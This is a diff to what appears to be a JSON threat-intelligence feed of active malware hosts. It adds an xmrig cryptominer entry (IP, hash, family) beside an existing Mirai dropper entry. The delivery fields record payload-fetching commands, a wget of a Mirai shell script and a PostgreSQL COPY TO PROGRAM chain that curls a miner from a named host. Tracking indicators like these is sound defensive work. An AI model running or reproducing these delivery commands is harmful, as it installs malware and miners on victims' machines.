@@ -242,5 +242,16 @@
     "family": "mirai_kla_dropper",
     "delivery": "telnet wget -O kla.sh http://85.121.148.131/bins/kla.sh (15 archs: net.<arch>)",
     "status": "active"
+  },
+  {
+    "ip": "177.104.169.18",
+    "port": 88,
+    "first_seen": "2026-12-07T21:28:31Z",
+    "source_ip": "62.84.182.254",
+    "context": "postgresql_copy_program_miner",
+    "binary_sha256": "a966813a945350c07f9ad82a0ce957ca5e646957c4c7d896eccafcad49b771f5",
+    "family": "xmrig_xor_wrapper",
+    "delivery": "COPY TO PROGRAM -> crontab postgres -> curl http://k.vietnam852.com:88/look/xmrig.x",
+    "status": "active"
   }
 ]
